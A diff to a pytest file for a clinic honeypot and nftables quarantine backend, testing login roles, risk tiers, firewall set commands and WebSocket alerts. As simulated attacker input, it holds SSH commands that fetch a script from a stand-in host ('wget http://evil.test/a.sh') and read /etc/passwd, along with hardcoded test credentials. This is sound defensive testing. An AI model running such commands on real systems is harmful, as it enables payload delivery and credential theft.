@@ -1,25 +1,42 @@
-"""Tests for containment validation, correlation engine, and FastAPI endpoints."""
+"""Tests for auth/RBAC, 3-tier risk policy, nftables sets, friendly names, and API."""
 
 from __future__ import annotations
 
+import subprocess
 import sys
 from pathlib import Path
+from typing import Any
 
 import pytest
 from fastapi.testclient import TestClient
+from starlette.websockets import WebSocketDisconnect
 
 PROJECT_ROOT = Path(__file__).resolve().parent.parent
 if str(PROJECT_ROOT) not in sys.path:
     sys.path.insert(0, str(PROJECT_ROOT))
 
+from backend.auth import DEFAULT_INGEST_KEY
 from backend.containment import (
     get_active_rules,
+    parse_nft_set_elements,
     quarantine_ip,
+    release_ip,
     reset_dry_run_rules,
     validate_target_ip,
 )
 from backend.db import init_db, verify_audit_chain
+from backend.devices import lookup_mac_address, resolve_friendly_name
 from backend.main import app
+
+
+INGEST_HEADERS = {"X-HMG-Ingest-Key": DEFAULT_INGEST_KEY}
+
+
+def _login_headers(client: TestClient, **payload: str) -> dict[str, str]:
+    resp = client.post("/api/auth/login", json=payload)
+    assert resp.status_code == 200, resp.text
+    token = resp.json()["access_token"]
+    return {"Authorization": f"Bearer {token}"}
 
 
 @pytest.fixture()
@@ -28,11 +45,84 @@ def api_client(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> TestClient:
     db_file = tmp_path / "test_engine.db"
     monkeypatch.setenv("HMG_DB_PATH", str(db_file))
     monkeypatch.setenv("HMG_NFT_DRY_RUN", "1")
+    monkeypatch.setenv("HMG_AUTH_DISABLED", "false")
     reset_dry_run_rules()
     init_db()
     with TestClient(app) as client:
         yield client
     reset_dry_run_rules()
+
+
+def test_auth_and_rbac_enforcement(api_client: TestClient) -> None:
+    # Health remains reachable
+    health = api_client.get("/api/health")
+    assert health.status_code == 200
+    assert health.json()["status"] == "ok"
+
+    # Unauthenticated requests rejected with 401
+    assert api_client.get("/api/incidents").status_code == 401
+    assert api_client.get("/api/devices").status_code == 401
+    assert api_client.post("/api/quarantine/10.10.10.10").status_code == 401
+    assert api_client.post("/api/settings/auto-block").status_code == 401
+    assert api_client.get("/api/auth/me").status_code == 401
+
+    # Event ingestion requires valid X-HMG-Ingest-Key
+    sample_event = {
+        "source_ip": "10.10.10.10",
+        "target_ip": "10.10.10.1",
+        "target_port": 8088,
+        "honeypot_service": "http_decoy",
+        "event_type": "http_probe",
+        "details": {"path": "/"},
+    }
+    assert api_client.post("/api/events", json=sample_event).status_code == 401
+    assert (
+        api_client.post(
+            "/api/events",
+            json=sample_event,
+            headers={"X-HMG-Ingest-Key": "wrong-key"},
+        ).status_code
+        == 401
+    )
+
+    # Wrong PIN / password rejected
+    assert api_client.post("/api/auth/login", json={"pin": "0000"}).status_code == 401
+    assert (
+        api_client.post(
+            "/api/auth/login",
+            json={"username": "analyst", "password": "bad-password"},
+        ).status_code
+        == 401
+    )
+
+    # Owner login works and enforces RBAC (403 on analyst-only endpoints)
+    owner_headers = _login_headers(api_client, pin="1234")
+    me_owner = api_client.get("/api/auth/me", headers=owner_headers)
+    assert me_owner.status_code == 200
+    assert me_owner.json() == {"actor": "owner:clinic-staff", "role": "owner"}
+
+    assert api_client.get("/api/incidents", headers=owner_headers).status_code == 200
+    assert api_client.get("/api/devices", headers=owner_headers).status_code == 200
+    assert api_client.get("/api/firewall/rules", headers=owner_headers).status_code == 403
+    assert api_client.get("/api/audit", headers=owner_headers).status_code == 403
+    assert api_client.get("/api/audit/verify", headers=owner_headers).status_code == 403
+    assert api_client.get("/api/settings", headers=owner_headers).status_code == 403
+    assert (
+        api_client.post("/api/settings/auto-block", headers=owner_headers).status_code
+        == 403
+    )
+
+    # Analyst login works and accesses everything
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
+    me_analyst = api_client.get("/api/auth/me", headers=analyst_headers)
+    assert me_analyst.status_code == 200
+    assert me_analyst.json() == {"actor": "analyst:analyst", "role": "analyst"}
+    assert api_client.get("/api/firewall/rules", headers=analyst_headers).status_code == 200
+    assert api_client.get("/api/audit", headers=analyst_headers).status_code == 200
+    assert api_client.get("/api/audit/verify", headers=analyst_headers).status_code == 200
+    assert api_client.get("/api/settings", headers=analyst_headers).status_code == 200
 
 
 def test_containment_rejects_protected_and_out_of_subnet_ips(
@@ -54,19 +144,118 @@ def test_containment_rejects_protected_and_out_of_subnet_ips(
             quarantine_ip(bad_ip, reason="invalid test")
 
     assert validate_target_ip("10.10.10.10") == "10.10.10.10"
-    first = quarantine_ip("10.10.10.10", reason="test")
-    second = quarantine_ip("10.10.10.10", reason="test")
+    first = quarantine_ip("10.10.10.10", reason="test", timeout_seconds=1800)
+    second = quarantine_ip("10.10.10.10", reason="test", timeout_seconds=1800)
     assert first["action"] == "quarantined"
+    assert first["timeout_seconds"] == 1800
     assert second["action"] == "already_quarantined"
     assert len(get_active_rules()) == 1
 
 
-def test_medium_risk_creates_pending_approval_without_auto_block(
+def test_nftables_set_commands_and_timeout_handling(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    calls: list[list[str]] = []
+
+    def fake_run(cmd: list[str], **kwargs: Any) -> subprocess.CompletedProcess[str]:
+        calls.append(cmd)
+        if "add" in cmd and len(calls) == 2:
+            return subprocess.CompletedProcess(
+                cmd, 1, stdout="", stderr="Error: Could not process rule: File exists"
+            )
+        if "delete" in cmd and len(calls) == 4:
+            return subprocess.CompletedProcess(
+                cmd,
+                1,
+                stdout="",
+                stderr="Error: Could not process rule: No such file or directory",
+            )
+        return subprocess.CompletedProcess(cmd, 0, stdout="", stderr="")
+
+    monkeypatch.setattr(subprocess, "run", fake_run)
+
+    res_add = quarantine_ip("10.10.10.10", timeout_seconds=900, dry_run=False)
+    assert res_add["action"] == "quarantined"
+    assert calls[0] == [
+        "sudo",
+        "-n",
+        "nft",
+        "add",
+        "element",
+        "inet",
+        "hmg_guard",
+        "quarantined_ips",
+        "{",
+        "10.10.10.10",
+        "timeout",
+        "900s",
+        "}",
+    ]
+
+    res_dup = quarantine_ip("10.10.10.10", timeout_seconds=900, dry_run=False)
+    assert res_dup["action"] == "already_quarantined"
+
+    res_del = release_ip("10.10.10.10", dry_run=False)
+    assert res_del["action"] == "released"
+    assert res_del["removed"] is True
+    assert calls[2] == [
+        "sudo",
+        "-n",
+        "nft",
+        "delete",
+        "element",
+        "inet",
+        "hmg_guard",
+        "quarantined_ips",
+        "{",
+        "10.10.10.10",
+        "}",
+    ]
+
+    res_del_missing = release_ip("10.10.10.10", dry_run=False)
+    assert res_del_missing["removed"] is False
+
+    sample_table = (
+        "table inet hmg_guard {\n"
+        "\tset quarantined_ips {\n"
+        "\t\ttype ipv4_addr\n"
+        "\t\tflags timeout\n"
+        "\t\ttimeout 1h\n"
+        "\t\telements = { 10.10.10.10 timeout 15m expires 14m52s }\n"
+        "\t}\n"
+        "\tchain forward {\n"
+        "\t\ttype filter hook forward priority filter; policy accept;\n"
+        "\t\tip saddr @quarantined_ips ip daddr 10.10.20.50 drop\n"
+        "\t}\n"
+        "}"
+    )
+    parsed = parse_nft_set_elements(sample_table)
+    assert len(parsed) == 1
+    assert parsed[0]["ip"] == "10.10.10.10"
+    assert parsed[0]["timeout"] == "15m"
+    assert parsed[0]["expires"] == "14m52s"
+
+    # Also verify space-indented nft output parses cleanly
+    space_indented_table = sample_table.replace("\t", "    ")
+    parsed_spaces = parse_nft_set_elements(space_indented_table)
+    assert len(parsed_spaces) == 1
+    assert parsed_spaces[0]["ip"] == "10.10.10.10"
+    assert parsed_spaces[0]["timeout"] == "15m"
+    assert parsed_spaces[0]["expires"] == "14m52s"
+
+
+def test_three_tier_risk_policy_and_multi_protocol_bonus(
     api_client: TestClient,
 ) -> None:
-    # SMB probe (+30) + HTTP /admin probe (+25) = 55 (Medium: 40-69)
+    owner_headers = _login_headers(api_client, pin="1234")
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
+
+    # 1. Single SMB probe (+30) -> noise tier (logged in DB, hidden from ?view=owner)
     smb_resp = api_client.post(
         "/api/events",
+        headers=INGEST_HEADERS,
         json={
             "source_ip": "10.10.10.10",
             "source_port": 44100,
@@ -80,10 +269,50 @@ def test_medium_risk_creates_pending_approval_without_auto_block(
     )
     assert smb_resp.status_code == 201
     assert smb_resp.json()["risk_score"] == 30
-    assert smb_resp.json()["incident"] is None
+    assert smb_resp.json()["risk_tier"] == "noise"
+    assert smb_resp.json()["incident"]["risk_tier"] == "noise"
 
-    http_resp = api_client.post(
+    assert api_client.get("/api/incidents?view=owner", headers=owner_headers).json() == []
+    detective_list = api_client.get("/api/incidents", headers=analyst_headers).json()
+    assert len(detective_list) == 1
+    assert detective_list[0]["risk_tier"] == "noise"
+
+    # 2. 3 HTTP probes including /admin on another device (+25 + 20 = 45) -> medium tier
+    for idx, path in enumerate(("/admin", "/login", "/.env")):
+        r = api_client.post(
+            "/api/events",
+            headers=INGEST_HEADERS,
+            json={
+                "source_ip": "10.10.10.20",
+                "source_port": 45000 + idx,
+                "target_ip": "10.10.10.1",
+                "target_port": 8088,
+                "honeypot_service": "http_decoy",
+                "event_type": "http_sensitive_probe",
+                "details": {"method": "GET", "path": path, "user_agent": "curl/8.5.0"},
+                "timestamp": f"2026-12-18T11:31:0{idx}Z",
+            },
+        )
+        assert r.status_code == 201
+
+    medium_incidents = api_client.get(
+        "/api/incidents?view=owner", headers=owner_headers
+    ).json()
+    assert len(medium_incidents) == 1
+    med = medium_incidents[0]
+    assert med["risk_score"] == 45
+    assert med["risk_tier"] == "medium"
+    assert med["status"] == "pending_approval"
+    assert med["friendly_name"] == "Front Desk PC"
+    assert "Front Desk PC" in med["owner_summary"]
+    assert "Block or Dismiss" in med["owner_summary"]
+    assert get_active_rules() == []
+
+    # 3. HTTP probe on 10.10.10.10 (already has SMB) triggers multi-protocol bonus:
+    # SMB (+30) + HTTP sensitive (+25) + multi-protocol (+20) = 75 -> high, auto_quarantined
+    http_lateral = api_client.post(
         "/api/events",
+        headers=INGEST_HEADERS,
         json={
             "source_ip": "10.10.10.10",
             "source_port": 44101,
@@ -91,28 +320,40 @@ def test_medium_risk_creates_pending_approval_without_auto_block(
             "target_port": 8088,
             "honeypot_service": "http_decoy",
             "event_type": "http_sensitive_probe",
-            "details": {
-                "method": "GET",
-                "path": "/admin",
-                "user_agent": "curl/8.5.0",
-            },
-            "timestamp": "2026-12-18T11:31:00Z",
+            "details": {"method": "GET", "path": "/admin", "user_agent": "curl/8.5.0"},
+            "timestamp": "2026-12-18T11:31:30Z",
         },
     )
-    assert http_resp.status_code == 201
-    body = http_resp.json()
-    assert body["risk_score"] == 55
-    assert body["incident"]["status"] == "pending_approval"
-    assert body["quarantine"] is None
-    assert get_active_rules() == []
+    assert http_lateral.status_code == 201
+    lat = http_lateral.json()
+    assert lat["risk_score"] == 75
+    assert lat["risk_tier"] == "high"
+    assert lat["incident"]["status"] == "auto_quarantined"
+    assert any(
+        r["rule_id"] == "multi_protocol_lateral_movement" and r["points"] == 20
+        for r in lat["risk_breakdown"]
+    )
+    assert "Unknown Device (10.10.10.10)" in lat["incident"]["owner_summary"]
+    assert "Clinic Billing Server" in lat["incident"]["owner_summary"]
+    assert "Undo" in lat["incident"]["owner_summary"]
+    assert all(
+        "defense evasion" not in (r.get("mitre_tactic", "").lower())
+        and "ta0005" not in (r.get("mitre_id", "").lower())
+        for r in lat["risk_breakdown"]
+    )
 
 
-def test_high_risk_sequence_auto_quarantines_and_records_audit(
+def test_high_risk_ssh_mitre_v20_firewall_table_and_audit_actors(
     api_client: TestClient,
 ) -> None:
-    # SSH login (+35) + SSH post-login cat /etc/passwd (+45) = 80 (>= 70)
-    login_resp = api_client.post(
+    owner_headers = _login_headers(api_client, pin="1234")
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
+
+    api_client.post(
         "/api/events",
+        headers=INGEST_HEADERS,
         json={
             "source_ip": "10.10.10.10",
             "source_port": 51001,
@@ -124,11 +365,9 @@ def test_high_risk_sequence_auto_quarantines_and_records_audit(
             "timestamp": "2026-12-18T11:32:00Z",
         },
     )
-    assert login_resp.status_code == 201
-    assert login_resp.json()["risk_score"] == 35
-
     cmd_resp = api_client.post(
         "/api/events",
+        headers=INGEST_HEADERS,
         json={
             "source_ip": "10.10.10.10",
             "source_port": 51001,
@@ -144,96 +383,105 @@ def test_high_risk_sequence_auto_quarantines_and_records_audit(
             "timestamp": "2026-12-18T11:32:20Z",
         },
     )
-    assert cmd_resp.status_code == 201
     body = cmd_resp.json()
     assert body["risk_score"] == 80
+    assert body["risk_tier"] == "high"
     assert body["incident"]["status"] == "auto_quarantined"
-    assert body["quarantine"]["action"] == "quarantined"
 
     incident_id = body["incident"]["id"]
-    detail = api_client.get(f"/api/incidents/{incident_id}").json()
-    assert detail["status"] == "auto_quarantined"
-    assert "cat /etc/passwd" in detail["iocs"]["commands"]
-    assert "root" in detail["iocs"]["usernames"]
-    assert any("T1110" in tag["id"] for tag in detail["mitre_tags"])
-    assert any("T1059" in tag["id"] for tag in detail["mitre_tags"])
-    assert len(detail["timeline"]) == 2
-    assert "automatically blocked" in detail["owner_summary"]
+    detail = api_client.get(
+        f"/api/incidents/{incident_id}", headers=owner_headers
+    ).json()
+    mitre_ids = {tag["id"] for tag in detail["mitre_tags"]}
+    assert "T1110" in mitre_ids
+    assert "T1087" in mitre_ids
+    assert all(tag.get("tactic") != "Defense Evasion" for tag in detail["mitre_tags"])
 
-    rules = api_client.get("/api/firewall/rules").json()
-    assert rules["count"] == 1
-    assert rules["rules"][0]["ip"] == "10.10.10.10"
+    # Firewall rules endpoint returns live table output & set elements
+    fw = api_client.get("/api/firewall/rules", headers=analyst_headers).json()
+    assert fw["table"] == "inet hmg_guard"
+    assert fw["set"] == "quarantined_ips"
+    assert "set quarantined_ips" in fw["raw"]
+    assert fw["count"] == 1
+    assert fw["elements"][0]["ip"] == "10.10.10.10"
 
-    audit_verify = api_client.get("/api/audit/verify").json()
-    assert audit_verify["valid"] is True
-    assert audit_verify["checked_records"] >= 3
+    # Owner releases IP; analyst toggles auto-block -> actors logged in audit chain
+    rel_resp = api_client.post("/api/release/10.10.10.10", headers=owner_headers)
+    assert rel_resp.status_code == 200
+    assert rel_resp.json()["incidents"][0]["status"] == "released"
 
-
-def test_manual_release_updates_status_and_keeps_audit_valid(
-    api_client: TestClient,
-) -> None:
-    api_client.post(
-        "/api/events",
-        json={
-            "source_ip": "10.10.10.10",
-            "target_ip": "10.10.10.1",
-            "target_port": 2222,
-            "honeypot_service": "ssh_decoy",
-            "event_type": "ssh_login_attempt",
-            "details": {"username": "admin", "session_id": "sess-2"},
-            "timestamp": "2026-12-18T11:35:00Z",
-        },
+    toggle_resp = api_client.post(
+        "/api/settings/auto-block", headers=analyst_headers
     )
-    api_client.post(
-        "/api/events",
-        json={
-            "source_ip": "10.10.10.10",
-            "target_ip": "10.10.10.1",
-            "target_port": 2222,
-            "honeypot_service": "ssh_decoy",
-            "event_type": "ssh_command",
-            "details": {
-                "username": "admin",
-                "command": "wget http://evil.test/payload.sh",
-                "session_id": "sess-2",
-            },
-            "timestamp": "2026-12-18T11:35:10Z",
-        },
-    )
+    assert toggle_resp.status_code == 200
+    assert toggle_resp.json()["auto_block_enabled"] is False
 
-    assert len(get_active_rules()) == 1
-
-    release_resp = api_client.post("/api/release/10.10.10.10")
-    assert release_resp.status_code == 200
-    release_body = release_resp.json()
-    assert release_body["release"]["action"] == "released"
-    assert release_body["incidents"][0]["status"] == "released"
-    assert get_active_rules() == []
-
-    incidents = api_client.get("/api/incidents").json()
-    assert incidents[0]["status"] == "released"
+    audit_entries = api_client.get("/api/audit", headers=analyst_headers).json()
+    actors = {entry["actor"] for entry in audit_entries}
+    assert "system:auto-block" in actors
+    assert "owner:clinic-staff" in actors
+    assert "analyst:analyst" in actors
 
     verify_res = verify_audit_chain()
     assert verify_res["valid"] is True
     assert verify_res["broken_at_id"] is None
 
 
-def test_settings_toggle_manual_quarantine_dismiss_and_ws(
+def test_friendly_device_names_and_mac_lookup_fallback(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    assert resolve_friendly_name("10.10.10.20") == "Front Desk PC"
+    assert resolve_friendly_name("10.10.20.50") == "Clinic Billing Server"
+    assert resolve_friendly_name("10.10.10.10") == "Unknown Device (10.10.10.10)"
+
+    def fake_fail(*args: Any, **kwargs: Any) -> Any:
+        raise FileNotFoundError("ip binary unavailable")
+
+    monkeypatch.setattr(subprocess, "run", fake_fail)
+    assert lookup_mac_address("10.10.10.20") is None
+
+    def fake_neigh(*args: Any, **kwargs: Any) -> subprocess.CompletedProcess[str]:
+        return subprocess.CompletedProcess(
+            args[0],
+            0,
+            stdout="10.10.10.20 dev br-lan lladdr AA:BB:CC:DD:EE:FF REACHABLE\n",
+            stderr="",
+        )
+
+    monkeypatch.setattr(subprocess, "run", fake_neigh)
+    assert lookup_mac_address("10.10.10.20") == "aa:bb:cc:dd:ee:ff"
+
+
+def test_settings_disable_auto_block_keeps_high_risk_pending_and_ws(
     api_client: TestClient,
 ) -> None:
-    health = api_client.get("/api/health").json()
-    assert health["status"] == "ok"
-    assert health["audit_valid"] is True
+    owner_headers = _login_headers(api_client, pin="1234")
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
 
-    # Disable auto-block so high-risk events remain pending_approval
-    toggle_resp = api_client.post("/api/settings/auto-block")
-    assert toggle_resp.status_code == 200
-    assert toggle_resp.json()["auto_block_enabled"] is False
-    assert api_client.get("/api/settings").json()["auto_block_enabled"] is False
+    api_client.post(
+        "/api/settings/auto-block",
+        headers=analyst_headers,
+        json={"auto_block_enabled": False},
+    )
 
-    with api_client.websocket_connect("/ws") as ws:
+    # Unauthenticated and invalid-token WebSocket connections rejected with 1008
+    with pytest.raises(WebSocketDisconnect) as exc_missing:
+        with api_client.websocket_connect("/ws"):
+            pass
+    assert exc_missing.value.code == 1008
+
+    with pytest.raises(WebSocketDisconnect) as exc_invalid:
+        with api_client.websocket_connect("/ws?token=invalid.jwt.token"):
+            pass
+    assert exc_invalid.value.code == 1008
+
+    ws_token = analyst_headers["Authorization"].split(" ", 1)[1]
+    with api_client.websocket_connect(f"/ws?token={ws_token}") as ws:
         api_client.post(
             "/api/events",
+            headers=INGEST_HEADERS,
             json={
                 "source_ip": "10.10.10.20",
                 "target_ip": "10.10.10.1",
@@ -246,46 +494,49 @@ def test_settings_toggle_manual_quarantine_dismiss_and_ws(
         )
         ws_msg = ws.receive_json()
         assert ws_msg["type"] == "event_received"
+        assert ws_msg["data"]["friendly_name"] == "Front Desk PC"
 
         resp = api_client.post(
             "/api/events",
+            headers=INGEST_HEADERS,
             json={
                 "source_ip": "10.10.10.20",
                 "target_ip": "10.10.10.1",
                 "target_port": 2222,
                 "honeypot_service": "ssh_decoy",
                 "event_type": "ssh_command",
-                "details": {"username": "nurse", "command": "uname -a", "session_id": "s-20"},
+                "details": {
+                    "username": "nurse",
+                    "command": "wget http://evil.test/a.sh",
+                    "session_id": "s-20",
+                },
                 "timestamp": "2026-12-18T11:36:10Z",
             },
         )
         assert resp.json()["risk_score"] == 80
+        assert resp.json()["risk_tier"] == "high"
         assert resp.json()["incident"]["status"] == "pending_approval"
+        assert any(tag["id"] == "T1105" for tag in resp.json()["mitre_tags"])
         assert get_active_rules() == []
 
-    # Manual quarantine then dismiss on another incident
-    q_resp = api_client.post("/api/quarantine/10.10.10.20")
+    # Manual quarantine by owner, protected IP still blocked with 400
+    q_resp = api_client.post("/api/quarantine/10.10.10.20", headers=owner_headers)
     assert q_resp.status_code == 200
     assert q_resp.json()["incident"]["status"] == "quarantined"
-    assert len(get_active_rules()) == 1
-
-    # Protected IP rejected by API
-    bad_q = api_client.post("/api/quarantine/10.10.20.50")
-    assert bad_q.status_code == 400
+    assert (
+        api_client.post("/api/quarantine/10.10.20.50", headers=owner_headers).status_code
+        == 400
+    )
 
     inc_id = q_resp.json()["incident"]["id"]
-    dismiss_resp = api_client.post(f"/api/incidents/{inc_id}/dismiss")
+    dismiss_resp = api_client.post(
+        f"/api/incidents/{inc_id}/dismiss", headers=owner_headers
+    )
     assert dismiss_resp.status_code == 200
     assert dismiss_resp.json()["status"] == "dismissed"
 
-    devices = api_client.get("/api/devices").json()
+    devices = api_client.get("/api/devices", headers=owner_headers).json()
     assert devices[0]["ip_address"] == "10.10.10.20"
+    assert devices[0]["friendly_name"] == "Front Desk PC"
     assert devices[0]["event_count"] == 2
-
-    events = api_client.get("/api/events?source_ip=10.10.10.20").json()
-    assert len(events) == 2
-
-    audit_entries = api_client.get("/api/audit").json()
-    assert len(audit_entries) >= 4
-    assert api_client.get("/api/audit/verify").json()["valid"] is True
-
+    assert api_client.get("/api/audit/verify", headers=analyst_headers).json()["valid"] is True
